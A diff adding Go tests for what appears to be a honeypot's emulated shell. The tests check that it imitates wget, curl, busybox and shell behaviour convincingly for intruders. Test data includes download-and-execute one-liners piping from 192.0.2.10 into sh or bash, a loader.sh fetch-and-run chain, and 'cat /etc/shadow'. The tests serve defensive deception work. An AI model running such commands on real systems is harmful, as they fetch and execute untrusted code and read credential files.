@@ -1,0 +1,458 @@
+package shell
+
+import (
+	"fmt"
+	"regexp"
+	"strconv"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/harperaa/gideon/v3/internal/persona"
+	"github.com/harperaa/gideon/v3/internal/shell/shelltest"
+	"github.com/stretchr/testify/assert"
+	"github.com/stretchr/testify/require"
+)
+
+// singleSession returns the shell of a single command.
+func singleSession(files *Files, user string) *Session {
+	s := testSession(LevelHost, user)
+	s.UseFiles(files, OwnerOf(user), false)
+	return s
+}
+
+// played is an answer with all that is known of it.
+type played struct {
+	Result
+	output string
+	delay  time.Duration
+}
+
+func (p played) stream(errors bool) string {
+	var text strings.Builder
+	for _, piece := range p.Pieces {
+		if piece.Error == errors {
+			text.WriteString(piece.Text)
+		}
+	}
+	return text.String()
+}
+
+func answerOf(t *testing.T, s *Session, command string) played {
+	t.Helper()
+	parsed := Parse(command)
+	output, ok := s.Static(parsed, testTime)
+	require.True(t, ok, command)
+	answer := played{output: output, delay: s.TakeDelay()}
+	if known := s.TakeResult(); known != nil {
+		answer.Result = *known
+	} else {
+		answer.Result = ResultOf(parsed, output)
+	}
+	return answer
+}
+
+// The chain leaves the session as a real shell would be.
+func TestPlay_Chain(t *testing.T) {
+	for user, directory := range map[string]string{"root": "/", "admin": "/tmp"} {
+		files, _ := testFiles()
+		s := fileSession(files, user)
+		for _, command := range shelltest.Chain()[:3] {
+			answer := answerOf(t, s, command)
+			assert.Empty(t, answer.output, command)
+			assert.Zero(t, answer.delay)
+			assert.Equal(t, "~", s.PromptDirectory())
+		}
+		assertSteps(t, s, []fileStep{{`echo "$persist_dir"`, directory}, {"cat /proc/mounts", strings.TrimSpace(s.host.MountTable())}})
+		download := answerOf(t, s, shelltest.Download)
+		assert.Contains(t, download.output, "'loader.sh' saved [")
+		assert.NotContains(t, download.output, "rm:")
+		assert.Positive(t, download.delay)
+		assert.LessOrEqual(t, download.delay, maxDelay)
+		assert.Equal(t, directory, s.PromptDirectory())
+		assertSteps(t, s, []fileStep{
+			{`echo "$persist_dir $dir"`, directory + " " + directory},
+			{"ls loader.sh", "loader.sh"},
+			{"[ -x loader.sh ] && echo yes", "yes"},
+			{"sh loader.sh; ./loader.sh", ""},
+			{"rm loader.sh", ""},
+			{"[ -f loader.sh ] || echo gone", "gone"},
+			{"./loader.sh", "bash: ./loader.sh: No such file or directory"},
+		})
+	}
+}
+
+// Without the commands before it, the first directory that the user can write
+// to is used.
+func TestPlay_UnknownDirectory(t *testing.T) {
+	files, _ := testFiles()
+	s := fileSession(files, "root")
+	s.Note(Parse("persist_dir=$(tool)"), "") // somebody else answered it
+	answerOf(t, s, shelltest.Download)
+	assert.Equal(t, "/tmp", s.PromptDirectory())
+	assertUnknown(t, s, `echo "$persist_dir"`)
+}
+
+func TestFetch_Formats(t *testing.T) {
+	const (
+		date  = `2026-03-04 05:06:0[7-9]`
+		file  = "http://192.0.2.10/a.bin"
+		speed = `\([0-9.]+ [KM]B/s\)`
+	)
+	quoted := regexp.QuoteMeta(file)
+	head := `--` + date + `--  ` + quoted + `\nConnecting to 192\.0\.2\.10:80\.\.\. connected\.\nHTTP request sent, awaiting response\.\.\. 200 OK\n` +
+		`Length: \d+ \(\d+K\) \[application/octet-stream\]\n`
+	meter := `  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current\n +Dload  Upload   Total   Spent    Left  Speed\n`
+	for _, tt := range []struct {
+		command, output, errors string
+		status                  int
+	}{
+		{"wget " + file, "", head + `Saving to: 'a\.bin'\n\n( +\d+K [. ]+ *\d+% .*\n)+\n` + date + ` ` + speed + ` - 'a\.bin' saved \[\d+/\d+\]\n\n`, 0},
+		{"wget -O /tmp/b " + file, "", head + `Saving to: '/tmp/b'\n\n(.*\n)+\n.* - '/tmp/b' saved \[\d+/\d+\]\n\n`, 0},
+		{"wget -nv " + file, "", date + ` URL:` + quoted + ` \[\d+/\d+\] -> "a\.bin" \[1\]\n`, 0},
+		{"wget -q " + file, "", "", 0},
+		{"wget " + file + " 2>/dev/null", "", "", 0},
+		{"wget " + file + " >/dev/null 2>&1", "", "", 0},
+		{"curl " + file + " -o a &> /dev/null", "", "", 0},
+		{"cd /tmp; wget -q " + file + " && echo done", `done\n`, "", 0},
+		{"wget -O /run/x " + file, "", `/run/x: Permission denied\n`, 1},
+		{"wget http://files.example/a", "", `--` + date + `--  http://files\.example/a\nResolving files\.example \(files\.example\)\.\.\. ` +
+			`failed: Name or service not known\.\nwget: unable to resolve host address 'files\.example'\n`, 4},
+		{"wget http://127.0.0.1/a", "", `--.*\nConnecting to 127\.0\.0\.1:80\.\.\. failed: Connection refused\.\n`, 4},
+		{"busybox wget -O /tmp/a " + file, "", `Connecting to 192\.0\.2\.10 \(192\.0\.2\.10:80\)\nsaving to '/tmp/a'\n` +
+			`a +100% \|\*{32}\| *\d+k?  0:00:00 ETA\n'/tmp/a' saved\n`, 0},
+		{"busybox wget -q " + file, "", "", 0},
+		{"busybox wget http://files.example/a", "", `wget: bad address 'files\.example'\n`, 1},
+		{"busybox curl " + file, "", `curl: applet not found\n`, 127},
+		{"curl -o a " + file, "", meter + `  0 .*\r100 .*\n`, 0},
+		{"curl -sO " + file, "", "", 0},
+		{"curl -# -o a " + file, "", `#{72} 100\.0%\n`, 0},
+		{"curl -s " + file, "", "", 56},
+		{"curl -sS " + file, "", `curl: \(56\) Recv failure: Connection reset by peer\n`, 56},
+		{"curl -s http://files.example/a", "", "", 6},
+		{"curl http://files.example/a", "", meter + `.*\ncurl: \(6\) Could not resolve host: files\.example\n`, 6},
+		{"curl -sSO http://127.0.0.1:81/a", "", `curl: \(7\) Failed to connect to 127\.0\.0\.1 port 81: Connection refused\n`, 7},
+		{"curl -s " + file + " | sh", "", "", 0},
+		{"wget -qO- " + file + " | bash", "", "", 0},
+		{`sh -c "$(curl -fsSL ` + file + `)"`, "", "", 0},
+		{"bash <(curl -s " + file + ")", "", "", 0},
+		{"wget -q http://files.example/a || curl -s -o b " + file, "", "", 0},
+		{"busybox curl " + file + " -o b || wget -q " + file + " -O b || echo no", "", `curl: applet not found\n`, 0},
+		{"for d in /data /tmp; do cd $d 2>/dev/null && break; done; pwd; wget -q " + file, `/tmp\n`, "", 0},
+	} {
+		files, _ := testFiles()
+		answer := answerOf(t, singleSession(files, "admin"), tt.command)
+		assert.Regexp(t, `\A`+tt.output+`\z`, answer.stream(false), tt.command)
+		assert.Regexp(t, `\A`+tt.errors+`\z`, answer.stream(true), tt.command)
+		assert.Equal(t, tt.status, answer.Status, tt.command)
+		assert.LessOrEqual(t, answer.delay, maxDelay, tt.command)
+	}
+}
+
+// A terminal shows other progress than a pipe.
+func TestFetch_Terminal(t *testing.T) {
+	files, _ := testFiles()
+	s := fileSession(files, "root")
+	assert.Regexp(t, `\na\.bin +100%\[=+>\] +[0-9.]+K +[-0-9.]+[KM]B/s    in [0-9.]+s +\n`, answerOf(t, s, "wget http://192.0.2.10/a.bin").output)
+	assert.NotContains(t, answerOf(t, s, "curl -o b http://192.0.2.10/a.bin").output, "\r")
+	assert.Equal(t, "curl: (56) Recv failure: Connection reset by peer", answerOf(t, s, "curl http://192.0.2.10/a.bin").output)
+}
+
+func TestFetch_Files(t *testing.T) {
+	files, _ := testFiles()
+	s := fileSession(files, "admin")
+	assertSteps(t, s, []fileStep{
+		{"cd /tmp", ""},
+		{"wget -q http://192.0.2.10/a.bin", ""},
+		{"wget -q http://192.0.2.10/a.bin", ""},
+		{"ls a.bin.1", "a.bin.1"},
+		{"wget -qO c http://192.0.2.10/c; curl -s http://192.0.2.10/c > d; busybox wget -q -O e http://192.0.2.10/c", ""},
+		{"wget -nc http://192.0.2.10/a.bin", "File 'a.bin' already there; not retrieving.\n\n"},
+		{"cp d f", ""},
+		{"head f", ForkError},
+		{"cat a.bin | wc -l", ForkError},
+	})
+	size := func(name string) string {
+		text, _, _ := strings.Cut(answerOf(t, s, "wc -c "+name).output, " ")
+		return text
+	}
+	assert.Equal(t, size("a.bin"), size("a.bin.1"))
+	for _, name := range []string{"d", "e", "f"} {
+		assert.Equal(t, size("c"), size(name))
+	}
+	assert.NotEqual(t, size("a.bin"), size("c"))
+}
+
+// The size belongs to the URL, whoever asks. All else changes a little, and
+// what is printed fits to the size and to the time that it takes.
+func TestFetch_Variation(t *testing.T) {
+	saved := regexp.MustCompile(`\(([0-9.]+) KB/s\) - 'x' saved \[(\d+)/`)
+	sizes, delays := map[string]bool{}, map[time.Duration]bool{}
+	for i := range 40 {
+		files, _ := testFiles()
+		user := []string{"root", "admin"}[i%2]
+		answer := answerOf(t, singleSession(files, user), "wget -O x http://192.0.2.10/same")
+		found := saved.FindStringSubmatch(answer.output)
+		require.NotNil(t, found, answer.output)
+		sizes[found[2]], delays[answer.delay] = true, true
+		size, _ := strconv.ParseFloat(found[2], 64)
+		speed, _ := strconv.ParseFloat(found[1], 64)
+		assert.InDelta(t, 540, speed, 361)
+		transfer := time.Duration(size / 1024 / speed * float64(time.Second))
+		assert.Greater(t, answer.delay, transfer)
+		assert.Less(t, answer.delay, transfer+maxLatency+20*time.Millisecond)
+	}
+	assert.Len(t, sizes, 1)
+	assert.Greater(t, len(delays), 10)
+}
+
+func TestSizeOf(t *testing.T) {
+	s := testSession(LevelHost, "root")
+	sizes := map[int]bool{}
+	for i := range 20 {
+		l, ok := parseLocation(fmt.Sprintf("192.0.2.10/%d", i))
+		require.True(t, ok)
+		sizes[s.sizeOf(l)] = true
+	}
+	assert.Greater(t, len(sizes), 15)
+	upper, _ := parseLocation("HTTP://192.0.2.10/a")
+	lower, _ := parseLocation("http://192.0.2.10/a")
+	assert.Equal(t, lower, upper)
+}
+
+// A download that is not understood is left to the fallback. It must still be
+// known as one, so that the model does not get it.
+func TestFetch_Unclear(t *testing.T) {
+	const file = "http://192.0.2.10/a"
+	for _, command := range []string{
+		"wget -b " + file, "wget -i list", "curl -d x=1 " + file, "curl -I " + file, "wget ftp://192.0.2.10/a", "wget http://[2001:db8::9]/a",
+		"wget http://3221225994/a", "wget http://0x7f.1/a", "wget http://u:p@192.0.2.10/a", "wget " + file + " " + file, "wget " + file + " &",
+		"wget https://192.0.2.10/a", "X=$(wget -qO- " + file + "); echo $X", "for i in $(cat list); do wget http://192.0.2.10/$i; done",
+		"while true; do wget -q " + file + "; sleep 5; done", "get() { wget $1; }; get " + file, "cat <<A | sh\nwget " + file + "\nA",
+		"wget -O /srv/x/y " + file, "wget " + file + " | tee log; ls /srv/y", "su -c 'wget " + file + "'", "find / -exec curl " + file + " \\;",
+		"for ((i=0;i<3;i++)); do curl " + file + "; done", "if [ -f /etc/x ]; then wget " + file + "; fi", "wget $(cat url)",
+		"echo " + file + " | xargs wget", "wget " + file + strings.Repeat("a", maxParsedBytes),
+	} {
+		files, _ := testFiles()
+		s := fileSession(files, "admin")
+		_, ok := s.Static(Parse(command), testTime)
+		assert.False(t, ok, "%.80s", command)
+		assert.True(t, s.Withholds(Parse(command)), "%.80s", command)
+		assert.Empty(t, files.owners, "%.80s", command)
+		assert.Zero(t, s.TakeDelay())
+	}
+	assert.False(t, testSession(LevelNone, "root").Withholds(Parse("wget "+file)), "the operator wants the model")
+	for _, command := range []string{"wget --version", "which wget", "command -v curl", "apt install wget", "echo wget " + file, "ls wget", "wget"} {
+		assert.False(t, Parse(command).Downloads(), command)
+	}
+}
+
+func TestPlay_Quiet(t *testing.T) {
+	for _, command := range []string{
+		"A=1", "a=$(id); b=$a", "[ -f /srv/x ]", "if [ -d /tmp ]; then A=1; else A=2; fi", "while read a b; do x=$b; done < /proc/mounts",
+		"for i in 1 2 3; do x=$((x+i)); done", `[ -n "$A" ] || A=2`, "export A=1; unset A", "true && :", "case a in b) echo x;; esac",
+		"for p in /proc/[0-9]*; do read x < $p/comm; done", "{ A=1; }; (cd /tmp)", "rm -rf /srv/none", "until true; do ls; done", "umask 077",
+		"ls /srv > /dev/null 2>&1", "if [ -f /srv/x ]; then kill -9 1 2>/dev/null; fi", "uname -a | grep -q Linux",
+	} {
+		files, _ := testFiles()
+		answer := answerOf(t, fileSession(files, "admin"), command)
+		assert.Empty(t, answer.output, command)
+	}
+	for _, command := range []string{
+		"if [ -f /srv/x ]; then ls; fi", "for p in /proc/[0-9]*; do cat $p/comm; done", "A=1; ls", "kill 1", "chmod +x /srv/y", "echo $A",
+		"while true; do ps; done", "[ -f /srv/x ] && cd /tmp", "sudo A=1", "for i in 1 2; do $i; done", "set -x", "env", "export", "A=1 id", "trap",
+		"while true; do :; done", "read x", "x=1 | cat -n /etc/passwd", "sh", "cat", "time ls", "eval $X",
+	} {
+		files, _ := testFiles()
+		assertUnknown(t, fileSession(files, "admin"), command)
+	}
+}
+
+func TestPlay_Values(t *testing.T) {
+	files, _ := testFiles()
+	s := fileSession(files, "admin")
+	assertSteps(t, s, []fileStep{
+		{`a=1; b="$a 2"; echo $b "$b"`, "1 2 1 2"},
+		{"echo $((a+2*3)) ${none:-x}", "7 x"},
+		{"for i in $b; do echo $i; done", "1\n2"},
+		{"n=0; while [ $n -lt 3 ]; do n=$((n+1)); [ $n = 2 ] && continue; echo $n; done", "1\n3"},
+		{"x=$(whoami); echo user:$x; false; echo $?", "user:admin\n1"},
+		{"case file.sh in *.txt) echo text;; *.[a-s]h) echo script;; esac", "script"},
+		{"(cd /tmp; pwd); pwd", "/tmp\n/home/admin"},
+		{"x=2 && [ $x -gt 1 ] && echo more || echo less", "more"},
+		{"echo a | while read l; do echo got $l; done", "got a"},
+		{"rm -rf /tmp/*; mkdir /tmp/d && cd /tmp/d && touch f && ls", "f"},
+		{"cd /tmp; rm -r d; ls d", "ls: cannot access 'd': No such file or directory"},
+		{"echo $HOME $USER", "/home/admin admin"},
+		{"for a in 1 2; do for b in 1 2; do echo $a$b; break 2; done; done", "11"},
+	})
+	assert.Equal(t, "/tmp", s.PromptDirectory())
+	s.Note(Parse("export B=$(date)"), "")
+	assertUnknown(t, s, `echo "$a"`)
+}
+
+// cd, ls, touch and "[ -w x ]" say the same about a directory.
+func TestDirectories_Agree(t *testing.T) {
+	const missing = "No such file or directory"
+	for _, user := range []string{"root", "admin"} {
+		for directory, writable := range map[string]bool{
+			"/tmp": true, "/var/tmp": true, "/dev/shm": true, Home(user): true, "/run": user == "root", "/dev": user == "root", "/": user == "root",
+			"/etc": user == "root",
+		} {
+			files, _ := testFiles()
+			s := fileSession(files, user)
+			assertSteps(t, s, []fileStep{
+				{"[ -w " + directory + " ] && echo yes || echo no", map[bool]string{true: "yes", false: "no"}[writable]},
+				{"cd " + directory, ""},
+			})
+			wrote := map[bool]string{false: "touch: cannot touch 'new': Permission denied"}[writable]
+			assertSteps(t, s, []fileStep{{"true; touch new", wrote}})
+		}
+		for _, directory := range []string{"/data", "/cache"} {
+			files, _ := testFiles()
+			assertSteps(t, fileSession(files, user), []fileStep{
+				{"[ -w " + directory + " ] || echo no", "no"},
+				{"[ -e " + directory + " ] || echo no", "no"},
+				{"cd " + directory, "bash: cd: " + directory + ": " + missing},
+				{"ls " + directory, "ls: cannot access '" + directory + "': " + missing},
+				{"true; touch " + directory + "/x", "touch: cannot touch '" + directory + "/x': " + missing},
+				{"mkdir -p /tmp" + directory + "; cd /tmp" + directory + "; pwd", "/tmp" + directory},
+			})
+		}
+	}
+	files, _ := testFiles()
+	assertSteps(t, fileSession(files, "admin"), []fileStep{{"[ -x /root ] || echo no", "no"}, {"cd /root", "bash: cd: /root: Permission denied"}})
+}
+
+func TestResultOf(t *testing.T) {
+	for _, tt := range []struct {
+		command, output string
+		errors          bool
+		status          int
+	}{
+		{"whoami", "root", false, 0}, {"echo", "\n", false, 0}, {"unknown", "bash: unknown: command not found", true, 127},
+		{"cd /data", "bash: cd: /data: No such file or directory", true, 1}, {"./x", "bash: ./x: Permission denied", true, 126},
+		{"./x", "bash: ./x: No such file or directory", true, 127}, {"cat a", "cat: a: Permission denied", true, 1},
+		{"ls a", "ls: cannot access 'a': No such file or directory", true, 2}, {"ls", ForkError, true, 254},
+		{"curl a.example", "curl: (6) Could not resolve host: a.example", true, 6},
+		{"wget 192.0.2.10", "Connecting to 192.0.2.10:80... failed: Connection refused.", true, 4},
+		{"wget a.example", "wget: unable to resolve host address 'a.example'", true, 4}, {"cat a", "bash: is fine", false, 0},
+	} {
+		result := ResultOf(Parse(tt.command), tt.output)
+		assert.Equal(t, tt.status, result.Status, tt.output)
+		require.Len(t, result.Pieces, 1)
+		assert.Equal(t, tt.errors, result.Pieces[0].Error, tt.output)
+		assert.Equal(t, strings.TrimSuffix(tt.output, "\n")+"\n", result.Pieces[0].Text)
+	}
+	assert.Equal(t, Result{}, ResultOf(Parse("cd /tmp"), ""))
+
+	files, _ := testFiles()
+	s := singleSession(files, "admin")
+	for command, status := range map[string]int{
+		"false": 1, "exit 3": 3, "true; false": 1, "! true": 1, "false || true": 0, "ls /data; true": 0, "ls /data": 2, "[ -d /data ]": 1,
+	} {
+		assert.Equal(t, status, answerOf(t, s, command).Status, command)
+	}
+	mixed := answerOf(t, s, "echo a; ls /data; echo b")
+	assert.Equal(t, "a\nb\n", mixed.stream(false))
+	assert.Equal(t, "ls: cannot access '/data': No such file or directory\n", mixed.stream(true))
+	assert.Equal(t, "x", answerOf(t, s, "echo -n x").stream(false))
+}
+
+func TestProse(t *testing.T) {
+	for command, output := range map[string]string{
+		"ls":         "I will list the files now.",
+		"ls -la":     "total 4\n\nI\u2019ve listed them.",
+		"ps aux":     "Here are the processes that are running on this host.",
+		"unknown":    "This tool would remove every file on the disk.",
+		"chmod +x x": "The file is now executable for everybody.",
+		"df | wc -l": shelltest.Prose,
+	} {
+		assert.True(t, Parse(command).Prose(output), command)
+	}
+	for command, output := range map[string]string{
+		"cat notes.txt": "I will be late today.", "ls": "total 4\n-rw-r--r-- 1 root root 12 Jan  1 00:00 I", "df -h": "Filesystem Size Used Avail Use% Mounted on",
+		"ls x": "ls: cannot access 'x': No such file or directory", "unknown": "bash: unknown: command not found",
+		"./x": "The backup of the disk is now complete.", "sudo ls": "Sorry, user admin may not run sudo on web01.", "ps": "",
+	} {
+		assert.False(t, Parse(command).Prose(output), command)
+	}
+}
+
+// Of several programs, an error is never about one that prints nothing.
+func TestDenied_Several(t *testing.T) {
+	for command, want := range map[string]string{
+		"rm -rf a; ps aux":                        "bash: /usr/bin/ps: Permission denied",
+		"rm -rf a; cat b; ps":                     ForkError,
+		"rm -rf a; chmod +x b":                    "",
+		"rm -rf a; for d in /x; do cd $d; done":   "",
+		"cat /etc/shadow | wc -l":                 ForkError,
+		"if [ -f /srv/a ]; then cat /srv/a; fi":   "cat: /srv/a: Permission denied",
+		"rm -rf a; echo $(cat b":                  ForkError,
+		"rm -rf a; ./x":                           "bash: ./x: Permission denied",
+		"rm -rf a; unknown":                       "bash: unknown: command not found",
+		"cd /srv; echo $A":                        ForkError,
+		"rm -f loader.sh; crontab -l; rm -f x.sh": "bash: /usr/bin/crontab: Permission denied",
+	} {
+		assert.Equal(t, want, Denied(Parse(command), "root"), command)
+	}
+}
+
+// A list of the model shows what the client made, and not what it removed.
+func TestSession_Complete(t *testing.T) {
+	files, _ := testFiles()
+	s := fileSession(files, "root")
+	assertSteps(t, s, []fileStep{{"cd /srv; mkdir /tmp/x; echo a > /tmp/m; echo b > /tmp/.h; rm -f /tmp/old", ""}})
+	assert.Equal(t, "a  m  x  z", s.Complete(Parse("ls /tmp"), "a  old  z"))
+	assert.Equal(t, "a\nm\nx\nz", s.Complete(Parse("ls /tmp"), "a\nold\nz"))
+	assert.Equal(t, "m  x", s.Complete(Parse("ls /tmp"), ""))
+	assert.Contains(t, s.Complete(Parse("ls -la /tmp"), "total 8\n-rw-r--r-- 1 root root 1 Jan  1 00:00 z"), " .h\n")
+	assert.Equal(t, "a  z", s.Complete(Parse("ls"), "a  z"), "another directory")
+	assert.Equal(t, "a  z", s.Complete(Parse("ls /tmp | cat"), "a  z"))
+	assert.Equal(t, "ls: x: Permission denied", s.Complete(Parse("ls /tmp"), "ls: x: Permission denied"))
+}
+
+func TestPlay_Bounded(t *testing.T) {
+	loop := "for i in 1 2 3 4 5 6 7 8 9; do "
+	files, _ := testFiles()
+	for _, command := range []string{
+		strings.Repeat("if true; then ", 3000), strings.Repeat("(", 3000), strings.Repeat("$((", 3000), strings.Repeat("x=$(", 3000),
+		strings.Repeat(loop, 10) + "x=$i;" + strings.Repeat("done;", 10), "while :; do :; done", "while :; do x=$x$x$x; done; wget http://192.0.2.10/a",
+		`x=aaaaaaaaaaaaaaaa; ` + strings.Repeat("x=$x$x$x$x; ", 40) + "echo $x", "a='eval $a'; eval $a",
+		"while :; do sh -c 'while :; do :; done'; done", "case " + strings.Repeat("a", 8000) + " in " + strings.Repeat("*a", 4000) + "b) ls;; esac",
+		"while :; do echo aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa; done", strings.Repeat("A=1; ", 5000), "for i in " + strings.Repeat("a ", 9000) + "; do touch $i; done",
+		"while :; do curl -s -o /tmp/a http://192.0.2.10/a; done", "x=9223372036854775807; echo $((x*x-1)); echo $((-x-1)); echo $((1/0))",
+		"echo $((" + strings.Repeat("-", 100) + "1))", "sleep 999999999; sleep NaN; sleep Inf", "${", "${x", "`", "$(`", "<(", "a <(", "x=<(ls", ">&", "[[ ", "case", "for",
+	} {
+		started := time.Now()
+		s := fileSession(files, "root")
+		s.Static(Parse(command), testTime)
+		s.LastResort(Parse(command), testTime)
+		assert.LessOrEqual(t, s.TakeDelay(), maxDelay)
+		assert.GreaterOrEqual(t, s.TakeDelay(), time.Duration(0))
+		assert.LessOrEqual(t, len(s.variables), maxVariables)
+		assert.Less(t, time.Since(started), 2*time.Second, "%.60s", command)
+	}
+
+	s := fileSession(files, "root")
+	for i := range 3 * maxVariables {
+		s.Static(Parse(fmt.Sprintf("v%d=%s", i, strings.Repeat("x", i*20))), testTime)
+	}
+	assert.Len(t, s.variables, maxVariables)
+	for _, v := range s.variables {
+		assert.LessOrEqual(t, len(v.text), maxVariableBytes)
+	}
+	assertUnknown(t, s, "echo $v190", "echo $v60")
+}
+
+// Only the installation knows how large a download is.
+func TestSizeOf_Private(t *testing.T) {
+	p, err := persona.ImplicitFor(nil)
+	require.NoError(t, err)
+	one := NewSession(persona.HostFor(p.Live(), "web01"), LevelHost, "root")
+	two := NewSession(persona.HostFor(p.Live(), "db01"), LevelHost, "admin")
+	l, _ := parseLocation(shelltest.URL)
+	assert.Equal(t, one.sizeOf(l), two.sizeOf(l), "on every service")
+	assert.GreaterOrEqual(t, one.sizeOf(l), 900)
+	assert.LessOrEqual(t, one.sizeOf(l), 9000)
+}
